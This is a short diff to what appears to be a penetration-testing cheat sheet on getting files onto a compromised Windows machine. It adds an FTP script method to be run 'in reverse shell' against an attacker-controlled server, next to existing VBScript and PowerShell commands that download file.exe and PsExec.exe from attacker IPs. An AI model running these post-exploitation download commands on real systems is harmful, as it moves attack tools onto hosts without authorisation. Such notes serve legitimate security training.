@@ -141,6 +141,22 @@
 ###### Execute
 `cscript wget.vbs http://10.1.1.1/file.exe file.exe`
 
+OR 
+
+###### In Kali
+`python -m pyftpdlib -p 21 -w`
+
+###### In reverse shell
+`echo open 10.10.10.10 > ftp.txt`
+`echo USER anonymous >> ftp.txt`
+`echo ftp >> ftp.txt`
+`echo bin >> ftp.txt`
+`echo GET file >> ftp.txt`
+`echo bye >> ftp.txt`
+
+###### Execute
+`ftp -v -n -s:ftp.txt`
+
 
 ###### Powershell Download
 `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://10.11.0.169/PsExec.exe','C:\Users\Bethany\Desktop\PsExec.exe')"`
